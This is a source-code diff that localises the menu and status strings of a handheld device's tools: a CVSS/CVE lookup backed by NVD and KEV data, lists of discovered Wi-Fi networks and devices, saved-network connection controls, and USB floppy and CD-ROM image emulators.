+                out.push_back({N_("Source"), tr("cve.org (live)")});
                 status = "LIVE";
                 kind = view::StatusPillKind::Ok;
             });
@@ -7943,19 +7952,19 @@ Screen make_pocket_cvss(VM& vm, AssetManager& assets, const Stage& st) {
     if (st.name == "calc") return std::make_unique<screen::CvssCalcScreen>(vm, assets, st.arg);
 
     if (st.name == "decode") {
-        return make_prompt(vm, assets, "Decode vector", "paste a CVSS:3.1/... vector", "",
+        return make_prompt(vm, assets, tr("Decode vector"), tr("paste a CVSS:3.1/... vector"), "",
                            [&vm](const std::string& v) { nav(vm, ToolId::PocketCvss, "calc", v); });
     }
 
-    if (d.items.empty()) return make_info(vm, assets, "Pocket CVSS", "CVE data not found");
+    if (d.items.empty()) return make_info(vm, assets, tr("Pocket CVSS"), "CVE data not found"); // i18n-ignore: error
 
     if (st.name == "search") {
-        return make_prompt(vm, assets, "Search CVE", "vendor, product, CVE id or keyword", "",
+        return make_prompt(vm, assets, tr("Search CVE"), tr("vendor, product, CVE id or keyword"), "",
                            [&vm](const std::string& q) { nav(vm, ToolId::PocketCvss, "results", q); });
     }
 
     if (st.name == "osearch" && st.arg.empty()) {
-        return make_prompt(vm, assets, "Search online", "keyword or CVE id (needs internet)", "",
+        return make_prompt(vm, assets, tr("Search online"), tr("keyword or CVE id (needs internet)"), "",
                            [&vm](const std::string& q) { nav(vm, ToolId::PocketCvss, "osearch", q); });
     }
     if (st.name == "osearch") {
@@ -7973,18 +7982,18 @@ Screen make_pocket_cvss(VM& vm, AssetManager& assets, const Stage& st) {
         const std::string url =
             "https://services.nvd.nist.gov/rest/json/cves/2.0?resultsPerPage=50&keywordSearch=" + enc(st.arg);
         if (!platform::curl_fetch(url, body, err, 12)) {
-            return make_info(vm, assets, "Online search",
-                             "No connection (" + err + ").\nOffline search still works from Search.");
+            return make_info(vm, assets, tr("Online search"),
+                             sfmt(tr("No connection (%s).\nOffline search still works from Search."), err.c_str()));
         }
         tools::CveData online;
         online.items = tools::cve_parse_nvd(body);
         if (online.items.empty())
-            return make_info(vm, assets, "Online search", "No cve.org results for: " + st.arg);
+            return make_info(vm, assets, tr("Online search"), sfmt(tr("No cve.org results for: %s"), st.arg.c_str()));
         int shown = 0, total = 0;
         auto sheet = std::make_unique<screen::CsvSheetScreen>(
-            vm, assets, "", "Online: " + st.arg, tools::cve_search_csv(online, "", 500, shown, total),
+            vm, assets, "", sfmt(tr("Online: %s"), st.arg.c_str()), tools::cve_search_csv(online, "", 500, shown, total),
             false, true);
-        sheet->set_status_note(std::to_string(shown) + " online results  -  Enter opens");
+        sheet->set_status_note(sfmt(trn("%d online result  -  Enter opens", "%d online results  -  Enter opens", shown), shown));
         auto* raw = sheet.get();
         const int id_col = raw->library_col_index("CVE");
         sheet->set_library_enter([&vm, raw, id_col](int data_row) {
@@ -7996,18 +8005,18 @@ Screen make_pocket_cvss(VM& vm, AssetManager& assets, const Stage& st) {
 
     if (st.name == "update" && st.arg.empty()) {
         std::vector<MenuEntry> e;
-        e.push_back({"Refresh known-exploited (live)",
+        e.push_back({tr("Refresh known-exploited (live)"),
                      [&vm]() { nav(vm, ToolId::PocketCvss, "update", "kev"); }});
-        e.push_back({"Download full library", [&vm]() { nav(vm, ToolId::PocketCvss, "update", "full"); }});
-        e.push_back({"Download recent library",
+        e.push_back({tr("Download full library"), [&vm]() { nav(vm, ToolId::PocketCvss, "update", "full"); }});
+        e.push_back({tr("Download recent library"),
                      [&vm]() { nav(vm, ToolId::PocketCvss, "update", "recent"); }});
-        return make_options(vm, assets, "CVE data update", std::move(e));
+        return make_options(vm, assets, tr("CVE data update"), std::move(e));
     }
 
     if (st.name == "update" && (st.arg == "full" || st.arg == "recent")) {
         const std::string url = st.arg == "full" ? cve_tier_url("full", kCveFullUrl)
                                                  : cve_tier_url("recent", kCveRecentUrl);
-        const std::string label = st.arg == "full" ? "Full library" : "Recent library";
+        const std::string label = st.arg == "full" ? tr("Full library") : tr("Recent library");
         return make_info_card(
             vm, assets, label,
             [url, label](std::atomic<bool>& cancel, screen::InfoScreen::Fields& out, std::string& status,
@@ -8015,9 +8024,9 @@ Screen make_pocket_cvss(VM& vm, AssetManager& assets, const Stage& st) {
                 (void)cancel;
                 std::string body, err;
                 if (!platform::curl_fetch(url, body, err)) {
-                    out.push_back({"Result", "Download failed (" + err + ")"});
+                    out.push_back({N_("Result"), "Download failed (" + err + ")"}); // i18n-ignore: error
                     out.push_back({"URL", url});
-                    status = "FAILED";
+                    status = "FAILED"; // i18n-ignore: error
                     kind = view::StatusPillKind::Error;
                     return;
                 }
@@ -8030,16 +8039,16 @@ Screen make_pocket_cvss(VM& vm, AssetManager& assets, const Stage& st) {
                 std::filesystem::rename(tmp, dest, ec);
                 if (ec || !tools::cve_db_available()) {
                     std::filesystem::remove(dest, ec);
-                    out.push_back({"Result", "Invalid or unsaveable pack"});
-                    status = "FAILED";
+                    out.push_back({N_("Result"), "Invalid or unsaveable pack"}); // i18n-ignore: error
+                    status = "FAILED"; // i18n-ignore: error
                     kind = view::StatusPillKind::Error;
                     return;
                 }
                 cve_data_invalidate();
-                out.push_back({"Installed", label});
-                out.push_back({"Library", tools::cve_db_meta()});
-                out.push_back({"Result", "Reopen the tool to apply."});
-                status = "SAVED";
+                out.push_back({N_("Installed"), label});
+                out.push_back({N_("Library"), tools::cve_db_meta()});
+                out.push_back({N_("Result"), tr("Reopen the tool to apply.")});
+                status = N_("SAVED");
                 kind = view::StatusPillKind::Ok;
             });
     }
@@ -8047,32 +8056,32 @@ Screen make_pocket_cvss(VM& vm, AssetManager& assets, const Stage& st) {
     if (st.name == "update") {  // st.arg == "kev": live refresh (merge CVSS from current pack)
         return make_info_card(
             vm, assets,
-            "CVE data update", [&assets](std::atomic<bool>& cancel, screen::InfoScreen::Fields& out,
+            tr("CVE data update"), [&assets](std::atomic<bool>& cancel, screen::InfoScreen::Fields& out,
                                          std::string& status, view::StatusPillKind& kind) {
                 (void)cancel;
                 const tools::CveData& cur = cve_data(assets);
                 const std::string cur_ver = cur.version;
                 const size_t cur_n = cur.items.size();
-                out.push_back({"Current", cur_ver.empty() ? "(none)" : cur_ver});
+                out.push_back({N_("Current"), cur_ver.empty() ? tr("(none)") : cur_ver});
                 std::string body, err;
                 if (!platform::curl_fetch(kCveKevFeedUrl, body, err)) {
-                    out.push_back({"Result", "Download failed (" + err + ")"});
-                    status = "FAILED";
+                    out.push_back({N_("Result"), "Download failed (" + err + ")"}); // i18n-ignore: error
+                    status = "FAILED"; // i18n-ignore: error
                     kind = view::StatusPillKind::Error;
                     return;
                 }
                 std::string perr;
                 tools::CveData merged = tools::cve_merge_kev(body, cur, perr);
                 if (merged.items.empty()) {
-                    out.push_back({"Result", "Invalid KEV data: " + (perr.empty() ? "empty" : perr)});
-                    status = "FAILED";
+                    out.push_back({N_("Result"), "Invalid KEV data: " + (perr.empty() ? "empty" : perr)}); // i18n-ignore: error
+                    status = "FAILED"; // i18n-ignore: error
                     kind = view::StatusPillKind::Error;
                     return;
                 }
-                out.push_back({"Latest", merged.version});
+                out.push_back({N_("Latest"), merged.version});
                 out.push_back({"CVEs", std::to_string(merged.items.size())});
                 if (merged.version == cur_ver && merged.items.size() == cur_n) {
-                    out.push_back({"Result", "Already up to date"});
+                    out.push_back({N_("Result"), tr("Already up to date")});
                     status = "OK";
                     kind = view::StatusPillKind::Ok;
                     return;
@@ -8081,8 +8090,8 @@ Screen make_pocket_cvss(VM& vm, AssetManager& assets, const Stage& st) {
                 std::error_code ec;
                 std::filesystem::create_directories(dir, ec);
                 if (!tools::cve_write_json(merged, dir + "/cve_kev.json")) {
-                    out.push_back({"Result", "Could not save to " + dir});
-                    status = "FAILED";
+                    out.push_back({N_("Result"), "Could not save to " + dir}); // i18n-ignore: error
+                    status = "FAILED"; // i18n-ignore: error
                     kind = view::StatusPillKind::Error;
                     return;
                 }
@@ -8090,21 +8099,21 @@ Screen make_pocket_cvss(VM& vm, AssetManager& assets, const Stage& st) {
                 for (const auto& c : merged.items)
                     if (c.cvss < 0) ++unscored;
                 cve_data_invalidate();  // next open reloads the new pack
-                out.push_back({"Result", "Updated. Reopen the tool to apply."});
+                out.push_back({N_("Result"), tr("Updated. Reopen the tool to apply.")});
                 if (unscored > 0)
-                    out.push_back({"Note", std::to_string(unscored) + " new, unscored until next release"});
-                status = "SAVED";
+                    out.push_back({N_("Note"), sfmt(trn("%d new, unscored until next release", "%d new, unscored until next release", unscored), unscored)});
+                status = N_("SAVED");
                 kind = view::StatusPillKind::Ok;
             });
     }
 
     if (st.name == "about") {
-        screen::InfoScreen::Fields f = {{"Catalog", d.version},
-                                        {"Released", d.date},
+        screen::InfoScreen::Fields f = {{N_("Catalog"), d.version},
+                                        {N_("Released"), d.date},
                                         {"KEV CVEs", std::to_string(d.items.size())},
-                                        {"Source", d.source}};
-        if (tools::cve_db_available()) f.push_back({"Library", tools::cve_db_meta()});
-        return make_info_card(vm, assets, "Pocket CVSS", std::move(f));
+                                        {N_("Source"), d.source}};
+        if (tools::cve_db_available()) f.push_back({N_("Library"), tools::cve_db_meta()});
+        return make_info_card(vm, assets, tr("Pocket CVSS"), std::move(f));
     }
 
     if (st.name == "results") {
@@ -8117,9 +8126,8 @@ Screen make_pocket_cvss(VM& vm, AssetManager& assets, const Stage& st) {
                               ? tools::cve_db_search_csv(query, 500, shown, total)
                               : tools::cve_search_csv(d, query, 500, shown, total);
         auto sheet = std::make_unique<screen::CsvSheetScreen>(
-            vm, assets, "", query.empty() ? "Pocket CVSS" : "CVE: " + query, std::move(csv), false, true);
-        sheet->set_status_note(std::to_string(shown) + " of " + std::to_string(total) +
-                               "  -  / search  o online");
+            vm, assets, "", query.empty() ? std::string(tr("Pocket CVSS")) : "CVE: " + query, std::move(csv), false, true);
+        sheet->set_status_note(sfmt(tr("%d of %d  -  / search  o online"), shown, total));
         auto* raw = sheet.get();
         const int id_col = raw->library_col_index("CVE");
         sheet->set_library_enter([&vm, raw, id_col](int data_row) {
@@ -8140,14 +8148,14 @@ Screen make_pocket_cvss(VM& vm, AssetManager& assets, const Stage& st) {
 
     // default: the tool home menu (arrow/enter driven — robust vs. key-remapped letters).
     std::vector<MenuEntry> e;
-    e.push_back({"Search vulnerabilities", [&vm]() { nav(vm, ToolId::PocketCvss, "search"); }});
-    e.push_back({"Search online (cve.org)", [&vm]() { nav(vm, ToolId::PocketCvss, "osearch"); }});
-    e.push_back({"Browse all (by score)", [&vm]() { nav(vm, ToolId::PocketCvss, "results"); }});
-    e.push_back({"CVSS calculator", [&vm]() { nav(vm, ToolId::PocketCvss, "calc"); }});
-    e.push_back({"Decode a vector", [&vm]() { nav(vm, ToolId::PocketCvss, "decode"); }});
-    e.push_back({"Check for updates", [&vm]() { nav(vm, ToolId::PocketCvss, "update"); }});
-    e.push_back({"About / data version", [&vm]() { nav(vm, ToolId::PocketCvss, "about"); }});
-    return make_options(vm, assets, "Pocket CVSS", std::move(e));
+    e.push_back({tr("Search vulnerabilities"), [&vm]() { nav(vm, ToolId::PocketCvss, "search"); }});
+    e.push_back({tr("Search online (cve.org)"), [&vm]() { nav(vm, ToolId::PocketCvss, "osearch"); }});
+    e.push_back({tr("Browse all (by score)"), [&vm]() { nav(vm, ToolId::PocketCvss, "results"); }});
+    e.push_back({tr("CVSS calculator"), [&vm]() { nav(vm, ToolId::PocketCvss, "calc"); }});
+    e.push_back({tr("Decode a vector"), [&vm]() { nav(vm, ToolId::PocketCvss, "decode"); }});
+    e.push_back({tr("Check for updates"), [&vm]() { nav(vm, ToolId::PocketCvss, "update"); }});
+    e.push_back({tr("About / data version"), [&vm]() { nav(vm, ToolId::PocketCvss, "about"); }});
+    return make_options(vm, assets, tr("Pocket CVSS"), std::move(e));
 }
 
 Screen make_discovered_networks(VM& vm, AssetManager& assets, const Stage& st) {
@@ -8157,19 +8165,19 @@ Screen make_discovered_networks(VM& vm, AssetManager& assets, const Stage& st) {
     }
     if (st.name == "detail" || st.name == "mapdetail") {
         auto fields = netlib::network_detail_fields(st.arg);
-        const std::string title = st.arg.empty() ? "Network" : st.arg;
-        return make_library_detail(vm, assets, title.size() > 28 ? title.substr(0, 28) : title,
+        const std::string title = st.arg.empty() ? tr("Network") : st.arg;
+        return make_library_detail(vm, assets, i18n::clip(title, 28),
                                    std::move(fields));
     }
     if (st.name == "search" && st.arg.empty()) {
-        return make_prompt(vm, assets, "Search networks", "SSID, BSSID or vendor", "",
+        return make_prompt(vm, assets, tr("Search networks"), tr("SSID, BSSID or vendor"), "",
                            [&vm](const std::string& q) { nav(vm, ToolId::DiscoveredNetworks, "search", q); });
     }
     // Default list, or search results when st.name == "search" with a query. Both query the DB.
     const bool searching = st.name == "search";
     auto built = searching ? netlib::search_discovered_sheet(st.arg) : netlib::build_discovered_sheet();
     auto sheet = std::make_unique<screen::CsvSheetScreen>(
-        vm, assets, "", searching ? "Search: " + st.arg : "Discovered Networks",
+        vm, assets, "", searching ? sfmt(tr("Search: %s"), st.arg.c_str()) : tr("Discovered Networks"),
         std::move(built.bytes), false, true);
     if (!built.status_note.empty()) sheet->set_status_note(std::move(built.status_note));
     auto* raw = sheet.get();
@@ -8192,7 +8200,8 @@ Screen make_discovered_networks(VM& vm, AssetManager& assets, const Stage& st) {
     sheet->set_library_nav_mid(view::ICON_INFO, open_detail, view::ICON_CH_GPS, open_map);
     sheet->set_library_extras([open_map](int data_row) {
         std::vector<view::widgets::ContextAction> extras;
-        extras.push_back({"Show on Map", view::ICON_CH_GPS, [open_map, data_row]() { open_map(data_row); }});
+        // i18n: max 168 px at 14
+        extras.push_back({tr("Show on Map"), view::ICON_CH_GPS, [open_map, data_row]() { open_map(data_row); }});
         return extras;
     });
     sheet->set_library_key([&vm](uint32_t key) {
@@ -8209,12 +8218,12 @@ Screen make_discovered_devices(VM& vm, AssetManager& assets, const Stage& st) {
     }
     if (st.name == "detail" || st.name == "mapdetail") {
         auto fields = netlib::device_detail_fields(st.arg);
-        const std::string title = st.arg.empty() ? "Device" : st.arg;
-        return make_library_detail(vm, assets, title.size() > 28 ? title.substr(0, 28) : title,
+        const std::string title = st.arg.empty() ? tr("Device") : st.arg;
+        return make_library_detail(vm, assets, i18n::clip(title, 28),
                                    std::move(fields));
     }
     auto built = netlib::build_discovered_devices_sheet();
-    auto sheet = std::make_unique<screen::CsvSheetScreen>(vm, assets, "", "Discovered Devices",
+    auto sheet = std::make_unique<screen::CsvSheetScreen>(vm, assets, "", tr("Discovered Devices"),
                                                           std::move(built.bytes), false, true);
     if (!built.status_note.empty()) sheet->set_status_note(std::move(built.status_note));
     auto* raw = sheet.get();
@@ -8237,7 +8246,8 @@ Screen make_discovered_devices(VM& vm, AssetManager& assets, const Stage& st) {
     sheet->set_library_nav_mid(view::ICON_INFO, open_detail, view::ICON_CH_GPS, open_map);
     sheet->set_library_extras([open_map](int data_row) {
         std::vector<view::widgets::ContextAction> extras;
-        extras.push_back({"Show on Map", view::ICON_CH_GPS, [open_map, data_row]() { open_map(data_row); }});
+        // i18n: max 168 px at 14
+        extras.push_back({tr("Show on Map"), view::ICON_CH_GPS, [open_map, data_row]() { open_map(data_row); }});
         return extras;
     });
     return sheet;
@@ -8246,14 +8256,14 @@ Screen make_discovered_devices(VM& vm, AssetManager& assets, const Stage& st) {
 Screen make_my_networks(VM& vm, AssetManager& assets, const Stage& st) {
     if (st.name == "detail") {
         auto fields = netlib::my_network_detail_fields(st.arg);
-        const std::string title = st.arg.empty() ? "Network" : st.arg;
-        return make_library_detail(vm, assets, title.size() > 28 ? title.substr(0, 28) : title,
+        const std::string title = st.arg.empty() ? tr("Network") : st.arg;
+        return make_library_detail(vm, assets, i18n::clip(title, 28),
                                    std::move(fields));
     }
     if (st.name == "scans") {
         const std::string ssid = st.arg;
         auto built = netlib::build_past_scans_sheet(ssid);
-        auto sheet = std::make_unique<screen::CsvSheetScreen>(vm, assets, "", ssid.empty() ? "Past scans" : ssid,
+        auto sheet = std::make_unique<screen::CsvSheetScreen>(vm, assets, "", ssid.empty() ? tr("Past scans") : ssid,
                                                               std::move(built.bytes), false, true);
         if (!built.status_note.empty()) sheet->set_status_note(std::move(built.status_note));
         sheet->set_library_back([&vm]() { nav(vm, ToolId::MyNetworks, ""); });
@@ -8270,7 +8280,7 @@ Screen make_my_networks(VM& vm, AssetManager& assets, const Stage& st) {
     }
 
     auto built = netlib::build_my_networks_sheet();
-    auto sheet = std::make_unique<screen::CsvSheetScreen>(vm, assets, "", "My Networks", std::move(built.bytes),
+    auto sheet = std::make_unique<screen::CsvSheetScreen>(vm, assets, "", tr("My Networks"), std::move(built.bytes),
                                                           false, true);
     if (!built.status_note.empty()) sheet->set_status_note(std::move(built.status_note));
 
@@ -8297,26 +8307,27 @@ Screen make_my_networks(VM& vm, AssetManager& assets, const Stage& st) {
         [raw, ssid_col, profile_col, connected_col, nmcli_ok, open_scans, open_detail](int data_row) {
             std::vector<view::widgets::ContextAction> extras;
             const std::string ssid = raw->library_cell(data_row, ssid_col);
-            extras.push_back({"Details", view::ICON_INFO, [open_detail, ssid]() { open_detail(ssid); }});
-            extras.push_back({"Past scans", view::ICON_CH_DISCOVERY, [open_scans, ssid]() { open_scans(ssid); }});
+            extras.push_back({tr("Details"), view::ICON_INFO, [open_detail, ssid]() { open_detail(ssid); }});
+            // i18n: max 168 px at 14
+            extras.push_back({tr("Past scans"), view::ICON_CH_DISCOVERY, [open_scans, ssid]() { open_scans(ssid); }});
             if (nmcli_ok) {
                 const std::string profile = raw->library_cell(data_row, profile_col);
                 const std::string connected = raw->library_cell(data_row, connected_col);
                 if (!profile.empty()) {
-                    extras.push_back({"Connect", view::ICON_CH_WIFI, [raw, ssid]() {
+                    extras.push_back({tr("Connect"), view::ICON_CH_WIFI, [raw, ssid]() {
                                           std::string err;
                                           if (platform::wifi_connect_known(ssid, err)) {
-                                              raw->flash_status("connected");
+                                              raw->flash_status(tr("connected"));
                                           } else {
                                               raw->flash_status(err.empty() ? "connect failed" : err);
                                           }
                                       }});
                 }
                 if (connected == "yes") {
-                    extras.push_back({"Disconnect", view::ICON_WIFI_OFF, [raw]() {
+                    extras.push_back({tr("Disconnect"), view::ICON_WIFI_OFF, [raw]() {
                                           std::string err;
                                           if (platform::wifi_disconnect(err)) {
-                                              raw->flash_status("disconnected");
+                                              raw->flash_status(tr("disconnected"));
                                           } else {
                                               raw->flash_status(err.empty() ? "disconnect failed" : err);
                                           }
@@ -8331,13 +8342,13 @@ Screen make_my_networks(VM& vm, AssetManager& assets, const Stage& st) {
 std::unique_ptr<screen::KvxScreen> make_discovery_screen(viewmodel::BaseViewModel& vm, AssetManager& assets) {
     std::vector<MenuEntry> e;
     {
-        MenuEntry entry{"Recon", [&vm]() { vm.open_tool(ToolId::Recon); }, view::tool_icon(ToolId::Recon)};
+        MenuEntry entry{tr("Recon"), [&vm]() { vm.open_tool(ToolId::Recon); }, view::tool_icon(ToolId::Recon)};
         entry.launch_id = "tool:recon";
         e.push_back(std::move(entry));
     }
     for (const auto& item : model::discovery_entries()) {
         const ToolId tid = item.id;
-        MenuEntry entry{item.label, [&vm, tid]() { vm.open_tool(tid); }, view::tool_icon(tid)};
+        MenuEntry entry{tr(item.label), [&vm, tid]() { vm.open_tool(tid); }, view::tool_icon(tid)};
         if (const auto* d = model::find_tool(tid); d && d->key) {
             entry.launch_id = std::string("tool:") + d->key;
         }
@@ -8346,8 +8357,8 @@ std::unique_ptr<screen::KvxScreen> make_discovery_screen(viewmodel::BaseViewMode
         }
         e.push_back(std::move(entry));
     }
-    if (e.empty()) e.push_back({"(no discovery tools)", [&vm]() { vm.go_back(); }});
-    return make_options(vm, assets, "Discovery", std::move(e));
+    if (e.empty()) e.push_back({tr("(no discovery tools)"), [&vm]() { vm.go_back(); }});
+    return make_options(vm, assets, tr("Discovery"), std::move(e));
 }
 
 // ---------------------------------------------------------------------------------------------
@@ -8363,7 +8374,7 @@ std::vector<MenuEntry> dir_menu(VM& vm, ToolId id, const std::string& dir, const
                                 const std::string& serve_stage) {
     const fs::path here = dir.empty() ? fs::path(default_dir) : fs::path(dir);
     std::vector<MenuEntry> rows;
-    rows.push_back(stage_entry(vm, id, ".. (up)", browse_stage, here.parent_path().string()));
+    rows.push_back(stage_entry(vm, id, tr(".. (up)"), browse_stage, here.parent_path().string()));
     std::error_code ec;
     std::vector<std::string> dirs, files;
     for (const auto& e : fs::directory_iterator(here, ec)) {
@@ -8384,7 +8395,7 @@ std::vector<MenuEntry> dir_menu(VM& vm, ToolId id, const std::string& dir, const
         rows.push_back(stage_entry(vm, id, d + "/", browse_stage, (here / d).string()));
     for (const auto& f : files)
         rows.push_back(stage_entry(vm, id, f, serve_stage, (here / f).string()));
-    if (dirs.empty() && files.empty()) rows.push_back({"(no " + ext + " files here)", {}});
+    if (dirs.empty() && files.empty()) rows.push_back({sfmt(tr("(no %s files here)"), ext.c_str()), {}});
     return rows;
 }
 
@@ -8394,12 +8405,13 @@ std::vector<MenuEntry> dir_menu(VM& vm, ToolId id, const std::string& dir, const
 screen::InfoScreen::LiveWorkerFn gadget_worker(std::function<bool(std::string&)> up,
                                                std::function<void()> down,
                                                std::function<platform::massstorage::Status()> poll,
-                                               std::string media_line, std::string ready_label) {
+                                               std::string media_line, std::string ready_label,
+                                               const char* esc_note) {
     return [up = std::move(up), down = std::move(down), poll = std::move(poll),
-            media_line = std::move(media_line), ready_label = std::move(ready_label)](
+            media_line = std::move(media_line), ready_label = std::move(ready_label), esc_note](
                std::atomic<bool>& cancel, const screen::InfoScreen::PublishFn& publish) {
         using LS = platform::massstorage::LinkState;
-        const screen::InfoScreen::Fields fields{{"Media", media_line}};
+        const screen::InfoScreen::Fields fields{{N_("Media"), media_line}, {"Esc", tr(esc_note)}};
         auto nap = [&](int tenths) {
             for (int i = 0; i < tenths && !cancel.load(); ++i)
                 std::this_thread::sleep_for(std::chrono::milliseconds(100));
@@ -8411,22 +8423,22 @@ screen::InfoScreen::LiveWorkerFn gadget_worker(std::function<bool(std::string&)>
                 if (up(err)) {
                     started = true;
                 } else {
-                    publish(fields, err.empty() ? "Waiting for the computer…" : err,
+                    publish(fields, err.empty() ? tr("Waiting for the computer…") : err,
                             view::StatusPillKind::Busy);
                     nap(10);
                     continue;
                 }
             }
             const platform::massstorage::Status s = poll();
-            std::string label;
+            const char* label = nullptr;
             view::StatusPillKind kind = view::StatusPillKind::Busy;
             switch (s.state) {
-            case LS::Ready: label = ready_label; kind = view::StatusPillKind::Ok; break;
-            case LS::Handshake: label = "Linking…"; break;
-            case LS::Waiting: label = "Plug the USB-C port into the computer (switch on Slave)."; break;
-            default: label = "Starting…"; break;
+            case LS::Ready: label = tr(ready_label.c_str()); kind = view::StatusPillKind::Ok; break;
+            case LS::Handshake: label = tr("Linking…"); break;
+            case LS::Waiting: label = tr("Connect the cable to the PC"); break;
+            default: label = tr("Starting…"); break;
             }
-            publish(fields, label + "   ·   Esc to stop", kind);
+            publish(fields, label, kind);
             nap(3);
         }
         if (started) down();
@@ -8437,41 +8449,41 @@ Screen make_floppy_emu(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::FloppyEmu;
     using Geom = platform::floppy::Geom;
     if (st.name.empty()) {
-        return make_options(vm, assets, "Floppy Emulator",
-                            {stage_entry(vm, id, "Insert floppy (read/write)", "browse_rw"),
-                             stage_entry(vm, id, "Insert floppy (write-protected)", "browse_ro"),
-                             stage_entry(vm, id, "Create blank 1.44M floppy", "ask1440"),
-                             stage_entry(vm, id, "Create blank 720K floppy", "ask720"),
-                             stage_entry(vm, id, "Help", "help")});
+        return make_options(vm, assets, tr("Floppy Emulator"),
+                            {stage_entry(vm, id, tr("Insert floppy (read/write)"), "browse_rw"),
+                             stage_entry(vm, id, tr("Insert floppy (write-protected)"), "browse_ro"),
+                             stage_entry(vm, id, tr("Create blank 1.44M floppy"), "ask1440"),
+                             stage_entry(vm, id, tr("Create blank 720K floppy"), "ask720"),
+                             stage_entry(vm, id, tr("Help"), "help")});
     }
     if (st.name == "help")
-        return make_info(vm, assets, "Floppy Emulator",
-                         "Serves a raw floppy image (.img) to a PC as a real USB floppy drive.\n\n"
-                         "The image must be exactly 1.44M (1,474,560 bytes) or 720K. Use Create to make "
-                         "a blank formatted one.\n\nSet the side USB switch to Slave and plug the right "
-                         "USB-C port into the PC. Esc stops sharing.");
+        return make_info(vm, assets, tr("Floppy Emulator"),
+                         tr("Serves a raw floppy image (.img) to a PC as a real USB floppy drive.\n\n"
+                            "The image must be exactly 1.44M (1,474,560 bytes) or 720K. Use Create to make "
+                            "a blank formatted one.\n\nSet the side USB switch to Slave and plug the right "
+                            "USB-C port into the PC. Esc stops sharing."));
     if (st.name == "ask1440")
-        return ask_then(vm, assets, id, "New 1.44M floppy", "name, e.g. disk.img", "", "mk1440");
+        return ask_then(vm, assets, id, tr("New 1.44M floppy"), tr("name, e.g. disk.img"), "", "mk1440");
     if (st.name == "ask720")
-        return ask_then(vm, assets, id, "New 720K floppy", "name, e.g. disk.img", "", "mk720");
+        return ask_then(vm, assets, id, tr("New 720K floppy"), tr("name, e.g. disk.img"), "", "mk720");
     if (st.name == "mk1440" || st.name == "mk720") {
         if (st.arg.empty()) return make_floppy_emu(vm, assets, {});
         std::string path, err;
         const bool ok = platform::floppy::create_image(
             st.arg, st.name == "mk720" ? Geom::F720 : Geom::F1440, path, err);
-        if (!ok) return make_info(vm, assets, "Floppy Emulator", "Could not create image:\n" + err);
+        if (!ok) return make_info(vm, assets, tr("Floppy Emulator"), "Could not create image:\n" + err);
         // Offer to mount the fresh image right away.
-        return make_options(vm, assets, "Created " + fs::path(path).filename().string(),
-                            {stage_entry(vm, id, "Insert now (read/write)", "serve_rw", path),
-                             stage_entry(vm, id, "Insert now (write-protected)", "serve_ro", path),
-                             stage_entry(vm, id, "Not now", "")});
+        return make_options(vm, assets, sfmt(tr("Created %s"), fs::path(path).filename().c_str()),
+                            {stage_entry(vm, id, tr("Insert now (read/write)"), "serve_rw", path),
+                             stage_entry(vm, id, tr("Insert now (write-protected)"), "serve_ro", path),
+                             stage_entry(vm, id, tr("Not now"), "")});
     }
     if (st.name == "browse_rw")
-        return make_options(vm, assets, "Pick .img (read/write)",
+        return make_options(vm, assets, tr("Pick .img (read/write)"),
                             dir_menu(vm, id, st.arg, platform::floppy::images_dir(), ".img", "browse_rw",
                                      "serve_rw"));
     if (st.name == "browse_ro")
-        return make_options(vm, assets, "Pick .img (write-protected)",
+        return make_options(vm, assets, tr("Pick .img (write-protected)"),
                             dir_menu(vm, id, st.arg, platform::floppy::images_dir(), ".img", "browse_ro",
                                      "serve_ro"));
     if (st.name == "serve_rw" || st.name == "serve_ro") {
@@ -8481,34 +8493,34 @@ Screen make_floppy_emu(VM& vm, AssetManager& assets, const Stage& st) {
         std::error_code ec;
         const auto size = fs::file_size(path, ec);
         if (ec || (size != platform::floppy::kBytes1440 && size != platform::floppy::kBytes720))
-            return make_info(vm, assets, "Floppy Emulator",
+            return make_info(vm, assets, tr("Floppy Emulator"),
                              "Not a floppy image. The file must be exactly 1.44M (1,474,560 bytes) "
                              "or 720K (737,280 bytes).");
         const Geom geom = size == platform::floppy::kBytes720 ? Geom::F720 : Geom::F1440;
         const std::string name = fs::path(path).filename().string();
         return make_info_card(
-            vm, assets, ro ? "Floppy (write-protected)" : "Floppy (read/write)",
+            vm, assets, ro ? tr("Floppy (write-protected)") : tr("Floppy (read/write)"),
             gadget_worker([path, ro, geom](std::string& e) { return platform::floppy::start(path, ro, geom, e); },
                           []() { std::string e; platform::floppy::stop(e); },
                           []() { return platform::floppy::status(); }, name,
-                          "Host sees a floppy drive."));
+                          N_("Host sees a floppy drive"), N_("Stops sharing")));
     }
-    return make_info(vm, assets, "Floppy Emulator", "Unknown step");
+    return make_info(vm, assets, tr("Floppy Emulator"), "Unknown step");
 }
 
 Screen make_cdrom_emu(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::CdromEmu;
     if (st.name.empty())
-        return make_options(vm, assets, "CD-ROM Emulator",
-                            {stage_entry(vm, id, "Insert disc", "browse"),
-                             stage_entry(vm, id, "Help", "help")});
+        return make_options(vm, assets, tr("CD-ROM Emulator"),
+                            {stage_entry(vm, id, tr("Insert disc"), "browse"),
+                             stage_entry(vm, id, tr("Help"), "help")});
     if (st.name == "help")
-        return make_info(vm, assets, "CD-ROM Emulator",
-                         "Serves an .iso to a PC as a real USB CD-ROM drive (read-only).\n\nSet the side "
-                         "USB switch to Slave and plug the right USB-C port into the PC. To swap discs, "
-                         "press Esc and pick another. Esc stops sharing.");
+        return make_info(vm, assets, tr("CD-ROM Emulator"),
+                         tr("Serves an .iso to a PC as a real USB CD-ROM drive (read-only).\n\nSet the side "
+                            "USB switch to Slave and plug the right USB-C port into the PC. To swap discs, "
+                            "press Esc and pick another. Esc stops sharing."));
     if (st.name == "browse")
-        return make_options(vm, assets, "Pick an .iso",
+        return make_options(vm, assets, tr("Pick an .iso"),
                             dir_menu(vm, id, st.arg, platform::massstorage::images_dir(), ".iso", "browse",
                                      "serve"));
     if (st.name == "serve") {
@@ -8526,9 +8538,10 @@ Screen make_cdrom_emu(VM& vm, AssetManager& assets, const Stage& st) {
             vm, assets, "CD-ROM",
             gadget_worker(std::move(up), []() { std::string e; platform::massstorage::stop(e); },
                           []() { return platform::massstorage::status(); }, name,
-                          "Host sees a CD-ROM drive — eject before Stop."));
+                          N_("Host sees a CD-ROM drive"),
+                          N_("Stops sharing. Eject the disc on the computer first.")));
     }
-    return make_info(vm, assets, "CD-ROM Emulator", "Unknown step");
+    return make_info(vm, assets, tr("CD-ROM Emulator"), "Unknown step");
 }
 
